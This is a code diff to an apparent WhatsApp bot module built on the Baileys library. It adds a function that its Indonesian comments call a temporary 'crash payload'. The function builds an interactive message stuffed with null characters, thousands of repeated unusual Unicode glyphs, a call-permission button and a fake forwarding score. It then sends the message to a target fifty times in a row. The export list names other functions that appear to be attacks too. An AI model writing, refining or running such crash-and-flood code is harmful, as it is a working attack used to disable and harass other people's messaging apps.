@@ -1,4 +1,4 @@
-const { proto, prepareWAMessageMedia } = require('@whiskeysockets/baileys');
+const { proto, prepareWAMessageMedia, generateWAMessageFromContent } = require('@whiskeysockets/baileys');
 const logger = require('../utils/logger');
 
 // JPEG 1x1 piksel yang dibundel lokal. Dipakai payload yang butuh media agar
@@ -649,6 +649,44 @@ async function crlNezFlow(sock, target) {
     }
 }
 
+// [SEMENTARA] Payload crsh alternatif. crlNezFlow di atas tetap disimpan
+// supaya bisa dikembalikan kapan saja.
+async function efci(sock, target) {
+  const msg = {
+    interactiveMessage: {
+      body: {
+        text: "\u0000T3P\u0000" + "𑇂𑆵𑆴𑆿".repeat(2000),
+      },
+      nativeFlowMessage: {
+        buttons: [
+          {
+            name: "call_permission_request",
+            buttonParamsJson: JSON.stringify({
+              icon: "DEFAULT",
+              action_selected: {},
+            }),
+          },
+        ],
+      },
+      contextInfo: {
+        mentionedJid: [target],
+        forwardingScore: 9999,
+        isForwarded: true,
+      },
+    },
+  };
+
+  for (let i = 0; i < 50; i++) {
+    const m = generateWAMessageFromContent(target, msg, {
+      userJid: sock.user?.id,
+    });
+    await sock.relayMessage(target, m.message, {
+      noSelfSync: true,
+      messageId: m.key.id,
+    });
+  }
+}
+
 module.exports = {
   sendHai, 
   banngb, 
@@ -660,5 +698,6 @@ module.exports = {
   SelatanArea, 
   groupBanss, 
   hu2n7sh, 
-  crlNezFlow
+  crlNezFlow,
+  efci
 };
